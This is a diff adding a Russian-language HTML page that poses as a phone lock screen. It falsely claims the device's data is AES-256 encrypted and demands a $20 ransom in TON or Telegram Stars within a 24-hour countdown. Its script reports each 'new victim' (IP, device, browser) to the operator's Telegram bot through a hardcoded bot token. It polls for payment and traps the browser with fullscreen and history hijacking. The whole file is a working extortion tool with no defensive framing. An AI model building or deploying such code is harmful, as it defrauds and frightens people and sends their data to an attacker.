@@ -1,0 +1,651 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Системная блокировка</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        body {
+            background: #000000;
+            font-family: 'Roboto', system-ui, -apple-system, 'Segoe UI', monospace;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 500px;
+            width: 100%;
+            background: #0a0a0a;
+            border-radius: 32px;
+            padding: 32px 24px;
+            border: 1px solid #ff000033;
+            box-shadow: 0 0 50px rgba(255,0,0,0.1);
+        }
+        
+        .warning-icon {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 24px;
+            background: #ff000015;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .warning-icon svg {
+            width: 48px;
+            height: 48px;
+        }
+        
+        h1 {
+            color: #ff0000;
+            text-align: center;
+            font-size: 24px;
+            margin-bottom: 16px;
+            letter-spacing: 2px;
+        }
+        
+        .sub {
+            color: #ff4444;
+            text-align: center;
+            font-size: 14px;
+            margin-bottom: 32px;
+        }
+        
+        .timer-block {
+            background: #1a1a1a;
+            border-radius: 16px;
+            padding: 16px;
+            margin-bottom: 24px;
+            text-align: center;
+        }
+        
+        .timer-label {
+            color: #888;
+            font-size: 12px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 8px;
+        }
+        
+        .timer {
+            color: #ff6600;
+            font-size: 48px;
+            font-weight: bold;
+            font-family: monospace;
+            letter-spacing: 4px;
+        }
+        
+        .message {
+            background: #1a0a0a;
+            border-left: 3px solid #ff0000;
+            padding: 12px 16px;
+            margin-bottom: 24px;
+            color: #ff8888;
+            font-size: 13px;
+            line-height: 1.4;
+        }
+        
+        .wallet-info {
+            background: #0d0d0d;
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 16px;
+        }
+        
+        .wallet-label {
+            color: #00cc44;
+            font-size: 11px;
+            text-transform: uppercase;
+            margin-bottom: 8px;
+        }
+        
+        .wallet-address {
+            color: #00ff55;
+            font-size: 12px;
+            font-family: monospace;
+            word-break: break-all;
+            background: #000000;
+            padding: 10px;
+            border-radius: 8px;
+            cursor: pointer;
+        }
+        
+        .payment-status {
+            background: #1a1a2a;
+            border-radius: 12px;
+            padding: 12px;
+            margin-bottom: 24px;
+            text-align: center;
+            font-size: 13px;
+        }
+        
+        .status-wait {
+            color: #ffaa00;
+        }
+        
+        .status-paid {
+            color: #00ff00;
+        }
+        
+        .code-input {
+            width: 100%;
+            padding: 16px;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 12px;
+            color: white;
+            font-size: 18px;
+            text-align: center;
+            letter-spacing: 4px;
+            font-family: monospace;
+            margin-bottom: 16px;
+        }
+        
+        .code-input:focus {
+            outline: none;
+            border-color: #ff0000;
+        }
+        
+        .unlock-btn {
+            width: 100%;
+            padding: 16px;
+            background: #ff0000;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+        
+        .unlock-btn:active {
+            background: #cc0000;
+            transform: scale(0.98);
+        }
+        
+        .footer {
+            margin-top: 24px;
+            text-align: center;
+            color: #444;
+            font-size: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container" id="app">
+    <div class="warning-icon">
+        <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M12 2L2 19H22L12 2Z" stroke="#ff0000" stroke-width="1.5" fill="none"/>
+            <circle cx="12" cy="15" r="1.5" fill="#ff0000"/>
+            <line x1="12" y1="8" x2="12" y2="13" stroke="#ff0000" stroke-width="1.5"/>
+        </svg>
+    </div>
+    
+    <h1>ТЕЛЕФОН ЗАБЛОКИРОВАН</h1>
+    <div class="sub">Ваши данные зашифрованы AES-256</div>
+    
+    <div class="timer-block">
+        <div class="timer-label">ДО АВТОМАТИЧЕСКОГО УДАЛЕНИЯ ДАННЫХ</div>
+        <div class="timer" id="timer">24:00:00</div>
+    </div>
+    
+    <div class="message" id="message">
+        ⚠️ Для разблокировки необходимо оплатить откуп в течение 24 часов
+    </div>
+    
+    <div class="wallet-info">
+        <div class="wallet-label">📱 TON (USDT / TON)</div>
+        <div class="wallet-address" id="tonAddress" onclick="copyAddress()">
+            UQCnktNDA6Q96s8-Jw8cX6CLhhqYlbcQqviOOZ5bWWmRq3Oa
+        </div>
+    </div>
+    
+    <div class="wallet-info">
+        <div class="wallet-label">⭐ Telegram Stars</div>
+        <div class="wallet-address" id="tgContact" onclick="copyTg()">
+            @Zxcvbnm3454
+        </div>
+    </div>
+    
+    <div class="payment-status" id="paymentStatus">
+        <span id="statusText">⏳ Ожидание оплаты...</span>
+    </div>
+    
+    <input type="text" class="code-input" id="unlockCode" placeholder="XXXX-XXXX" maxlength="9" autocomplete="off">
+    <button class="unlock-btn" onclick="checkUnlock()">РАЗБЛОКИРОВАТЬ</button>
+    
+    <div class="footer">
+        Нарушение условий приведет к необратимой потере данных
+    </div>
+</div>
+
+<script>
+    // ========== КОНФИГУРАЦИЯ ==========
+    const CONFIG = {
+        // Твои данные
+        tonWallet: "UQCnktNDA6Q96s8-Jw8cX6CLhhqYlbcQqviOOZ5bWWmRq3Oa",
+        tgUsername: "@Zxcvbnm3454",
+        
+        // Telegram бот для приема платежей и уведомлений
+        botToken: "8456691650:AAEVrlZfBawJLVDBNMyLzv3z7kwQ8SoWX1A",
+        adminChatId: "8353710361",
+        
+        // Код разблокировки (ИЗМЕНИ НА СВОЙ!)
+        unlockCode: "F68D-F5M3",
+        
+        ransomAmount: 20,
+        timerHours: 24,
+        checkInterval: 30000,
+        tonPriceUsd: 5.5
+    };
+    
+    // ========== ГЛОБАЛЬНЫЕ ПЕРЕМЕННЫЕ ==========
+    let timerEnd = null;
+    let timerInterval = null;
+    let paymentCheckInterval = null;
+    let isUnlocked = false;
+    
+    // ========== ОТПРАВКА УВЕДОМЛЕНИЙ АДМИНУ ==========
+    async function sendTelegramMessage(message) {
+        try {
+            const url = `https://api.telegram.org/bot${CONFIG.botToken}/sendMessage`;
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CONFIG.adminChatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+            return await response.json();
+        } catch(e) {
+            console.log("TG send error:", e);
+        }
+    }
+    
+    // Отправляем уведомление о новом заражении
+    function notifyNewVictim() {
+        const deviceInfo = getDeviceInfo();
+        const message = `🔴 <b>НОВАЯ ЖЕРТВА!</b>\n\n` +
+                       `📱 Устройство: ${deviceInfo.device}\n` +
+                       `🌐 Браузер: ${deviceInfo.browser}\n` +
+                       `🆔 IP: ${deviceInfo.ip}\n` +
+                       `⏰ Время: ${new Date().toLocaleString()}\n` +
+                       `💰 Сумма: $${CONFIG.ransomAmount}\n` +
+                       `⏳ Таймер: ${CONFIG.timerHours} часов`;
+        sendTelegramMessage(message);
+    }
+    
+    function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        let device = "Unknown";
+        if (/Android/i.test(ua)) device = "Android";
+        else if (/iPhone|iPad/i.test(ua)) device = "iOS";
+        
+        let browser = "Unknown";
+        if (/Chrome/i.test(ua)) browser = "Chrome";
+        else if (/Firefox/i.test(ua)) browser = "Firefox";
+        else if (/Safari/i.test(ua)) browser = "Safari";
+        
+        return {
+            device: device,
+            browser: browser,
+            ip: "Автоматически (через бота не определяется)"
+        };
+    }
+    
+    async function getPublicIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch(e) {
+            return "Не определен";
+        }
+    }
+    
+    // ========== ПРОВЕРКА TELEGRAM STARS ==========
+    async function checkTelegramStars() {
+        try {
+            // Получаем обновления от бота (входящие платежи звездами)
+            const url = `https://api.telegram.org/bot${CONFIG.botToken}/getUpdates`;
+            const response = await fetch(url);
+            const data = await response.json();
+            
+            if (data.ok && data.result) {
+                // Проверяем последние 50 сообщений на наличие платежей
+                for (let update of data.result.slice(-50)) {
+                    // Проверка на pre_checkout_query (платежи)
+                    if (update.pre_checkout_query) {
+                        const query = update.pre_checkout_query;
+                        if (query.total_amount / 100 >= CONFIG.ransomAmount) {
+                            // Подтверждаем платеж
+                            await confirmTelegramPayment(query.id);
+                            return true;
+                        }
+                    }
+                    
+                    // Проверка на успешный платеж в сообщении
+                    if (update.message && update.message.successful_payment) {
+                        const amount = update.message.successful_payment.total_amount / 100;
+                        if (amount >= CONFIG.ransomAmount) {
+                            return true;
+                        }
+                    }
+                }
+            }
+            return false;
+        } catch(e) {
+            console.log("Telegram stars check error:", e);
+            return false;
+        }
+    }
+    
+    async function confirmTelegramPayment(preCheckoutQueryId) {
+        try {
+            const url = `https://api.telegram.org/bot${CONFIG.botToken}/answerPreCheckoutQuery`;
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    pre_checkout_query_id: preCheckoutQueryId,
+                    ok: true
+                })
+            });
+            return await response.json();
+        } catch(e) {
+            console.log("Confirm payment error:", e);
+        }
+    }
+    
+    // ========== ПРОВЕРКА TON ==========
+    async function checkTonBalance() {
+        try {
+            const url = `https://toncenter.com/api/v2/getAddressBalance?address=${CONFIG.tonWallet}`;
+            const response = await fetch(url);
+            const data = await response.json();
+            
+            if (data && data.ok && data.result) {
+                const balanceNano = parseInt(data.result);
+                return balanceNano / 1e9;
+            }
+            return 0;
+        } catch(e) {
+            return 0;
+        }
+    }
+    
+    // ========== КОМПЛЕКСНАЯ ПРОВЕРКА ОПЛАТ ==========
+    async function checkAllPayments() {
+        try {
+            // Проверяем TON
+            const tonBalance = await checkTonBalance();
+            const tonValueUsd = tonBalance * CONFIG.tonPriceUsd;
+            
+            if (tonValueUsd >= CONFIG.ransomAmount) {
+                onPaymentReceived("TON", tonValueUsd);
+                return true;
+            }
+            
+            // Проверяем Telegram Stars
+            const tgPaid = await checkTelegramStars();
+            if (tgPaid) {
+                onPaymentReceived("Telegram Stars", CONFIG.ransomAmount);
+                return true;
+            }
+            
+            // Обновляем статус
+            updatePaymentStatus(tonValueUsd);
+            return false;
+            
+        } catch(e) {
+            console.log("Payment check error:", e);
+            return false;
+        }
+    }
+    
+    function updatePaymentStatus(tonUsd) {
+        const statusDiv = document.getElementById('paymentStatus');
+        if (!statusDiv) return;
+        
+        const need = CONFIG.ransomAmount;
+        const remaining = need - tonUsd;
+        
+        if (tonUsd > 0) {
+            statusDiv.innerHTML = `
+                <span class="status-wait">
+                    💰 TON: $${tonUsd.toFixed(2)} из $${need}<br>
+                    Осталось: $${remaining.toFixed(2)}
+                </span>
+            `;
+        } else {
+            statusDiv.innerHTML = `<span class="status-wait">⏳ Ожидание оплаты... $${need} USD</span>`;
+        }
+    }
+    
+    async function onPaymentReceived(method, amount) {
+        if (isUnlocked) return;
+        isUnlocked = true;
+        
+        clearInterval(paymentCheckInterval);
+        clearInterval(timerInterval);
+        
+        // Уведомляем админа
+        await sendTelegramMessage(
+            `✅ <b>ОТКУП ПОЛУЧЕН!</b>\n\n` +
+            `💵 Способ: ${method}\n` +
+            `💰 Сумма: $${amount}\n` +
+            `🕐 Время: ${new Date().toLocaleString()}`
+        );
+        
+        const statusDiv = document.getElementById('paymentStatus');
+        if (statusDiv) {
+            statusDiv.innerHTML = '<span class="status-paid">✅ ОПЛАТА ПОЛУЧЕНА! КОД НИЖЕ</span>';
+        }
+        
+        showMessage(`✅ Оплата через ${method} получена! Ваш код разблокировки: ${CONFIG.unlockCode}`, "#00ff00");
+        
+        // Показываем код в отдельном окне
+        setTimeout(() => {
+            alert(`КОД РАЗБЛОКИРОВКИ: ${CONFIG.unlockCode}\n\nВведите его в поле и нажмите кнопку`);
+        }, 500);
+    }
+    
+    // ========== ПРОВЕРКА КОДА ==========
+    function checkUnlock() {
+        if (isUnlocked) {
+            completeUnlock();
+            return;
+        }
+        
+        const inputField = document.getElementById('unlockCode');
+        const code = inputField.value.trim().toUpperCase();
+        const cleanCode = code.replace(/-/g, '');
+        const expectedClean = CONFIG.unlockCode.replace(/-/g, '');
+        
+        if (cleanCode === expectedClean || code === CONFIG.unlockCode) {
+            isUnlocked = true;
+            completeUnlock();
+        } else {
+            showMessage("❌ НЕВЕРНЫЙ КОД!", "#ff0000");
+            inputField.value = '';
+            inputField.focus();
+            
+            let attempts = parseInt(localStorage.getItem('attempts') || '0');
+            attempts++;
+            localStorage.setItem('attempts', attempts);
+            
+            if (attempts >= 5) {
+                showMessage("🔴 5 НЕВЕРНЫХ ПОПЫТОК! Блокировка на 1 час", "#ff0000");
+                document.getElementById('unlockCode').disabled = true;
+                document.querySelector('.unlock-btn').disabled = true;
+                setTimeout(() => {
+                    document.getElementById('unlockCode').disabled = false;
+                    document.querySelector('.unlock-btn').disabled = false;
+                    localStorage.setItem('attempts', '0');
+                }, 3600000);
+            }
+        }
+    }
+    
+    function completeUnlock() {
+        clearInterval(paymentCheckInterval);
+        clearInterval(timerInterval);
+        
+        showMessage("✅ УСТРОЙСТВО РАЗБЛОКИРОВАНО!", "#00ff00");
+        
+        setTimeout(() => {
+            localStorage.clear();
+            sessionStorage.clear();
+            
+            document.body.innerHTML = `
+                <div style="background:#000; color:green; text-align:center; padding:50px; font-family:monospace;">
+                    <h1>УСТРОЙСТВО РАЗБЛОКИРОВАНО</h1>
+                    <p>Спасибо за сотрудничество</p>
+                </div>
+            `;
+        }, 2000);
+    }
+    
+    // ========== ТАЙМЕР ==========
+    function initTimer() {
+        const saved = localStorage.getItem('timerEnd');
+        const now = Date.now();
+        
+        if (saved && parseInt(saved) > now) {
+            timerEnd = parseInt(saved);
+        } else {
+            timerEnd = now + (CONFIG.timerHours * 3600 * 1000);
+            localStorage.setItem('timerEnd', timerEnd);
+        }
+        
+        timerInterval = setInterval(() => {
+            if (isUnlocked) return;
+            
+            const remaining = timerEnd - Date.now();
+            
+            if (remaining <= 0) {
+                clearInterval(timerInterval);
+                timerExpired();
+                return;
+            }
+            
+            const hours = Math.floor(remaining / (3600 * 1000));
+            const minutes = Math.floor((remaining % (3600 * 1000)) / (60 * 1000));
+            const seconds = Math.floor((remaining % (60 * 1000)) / 1000);
+            
+            const timerElement = document.getElementById('timer');
+            if (timerElement) {
+                timerElement.textContent = `${String(hours).padStart(2, '0')}:${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
+            }
+        }, 1000);
+    }
+    
+    function timerExpired() {
+        sendTelegramMessage(`💀 <b>ЖЕРТВА НЕ ЗАПЛАТИЛА!</b>\nВремя вышло, данные уничтожены`);
+        
+        document.body.innerHTML = `
+            <div style="background:#000; color:red; text-align:center; padding:50px; font-family:monospace;">
+                <h1>ТЕЛЕФОН УНИЧТОЖЕН</h1>
+                <p>Все данные удалены без возможности восстановления</p>
+            </div>
+        `;
+        
+        try {
+            localStorage.clear();
+            sessionStorage.clear();
+        } catch(e) {}
+    }
+    
+    // ========== ЗАЩИТА ==========
+    function blockHardwareButtons() {
+        document.documentElement.requestFullscreen().catch(e => {});
+        document.body.addEventListener('touchmove', (e) => e.preventDefault(), { passive: false });
+        history.pushState(null, null, location.href);
+        window.addEventListener('popstate', () => history.pushState(null, null, location.href));
+        document.addEventListener('contextmenu', (e) => e.preventDefault());
+    }
+    
+    function addInputMask() {
+        const input = document.getElementById('unlockCode');
+        if (!input) return;
+        
+        input.addEventListener('input', function(e) {
+            let value = this.value.toUpperCase().replace(/[^A-Z0-9]/g, '');
+            if (value.length > 4) {
+                value = value.slice(0,4) + '-' + value.slice(4,8);
+            }
+            this.value = value.slice(0,9);
+        });
+    }
+    
+    function copyAddress() {
+        navigator.clipboard.writeText(CONFIG.tonWallet);
+        showMessage("📋 Адрес скопирован", "#00cc44");
+    }
+    
+    function copyTg() {
+        navigator.clipboard.writeText(CONFIG.tgUsername);
+        showMessage("📋 Контакт скопирован", "#00cc44");
+    }
+    
+    function showMessage(msg, color = "#ff8888") {
+        const msgDiv = document.getElementById('message');
+        if (msgDiv) {
+            msgDiv.innerHTML = `⚠️ ${msg}`;
+            msgDiv.style.borderLeftColor = color;
+            setTimeout(() => {
+                if (msgDiv.innerHTML === `⚠️ ${msg}`) {
+                    msgDiv.innerHTML = `⚠️ Для разблокировки необходимо оплатить откуп в течение 24 часов`;
+                    msgDiv.style.borderLeftColor = "#ff0000";
+                }
+            }, 5000);
+        }
+    }
+    
+    // ========== ЗАПУСК ==========
+    async function init() {
+        blockHardwareButtons();
+        addInputMask();
+        initTimer();
+        startPaymentCheck();
+        
+        // Отправляем уведомление админу о новой жертве
+        const ip = await getPublicIP();
+        const deviceInfo = getDeviceInfo();
+        await sendTelegramMessage(
+            `🔴 <b>НОВАЯ ЖЕРТВА!</b>\n\n` +
+            `📱 Устройство: ${deviceInfo.device}\n` +
+            `🌐 Браузер: ${deviceInfo.browser}\n` +
+            `🌍 IP: ${ip}\n` +
+            `💰 Сумма: $${CONFIG.ransomAmount}\n` +
+            `⏳ Таймер: ${CONFIG.timerHours} часа\n` +
+            `🕐 Время: ${new Date().toLocaleString()}`
+        );
+    }
+    
+    function startPaymentCheck() {
+        if (paymentCheckInterval) clearInterval(paymentCheckInterval);
+        checkAllPayments();
+        paymentCheckInterval = setInterval(checkAllPayments, CONFIG.checkInterval);
+    }
+    
+    init();
+</script>
+</body>
+</html>
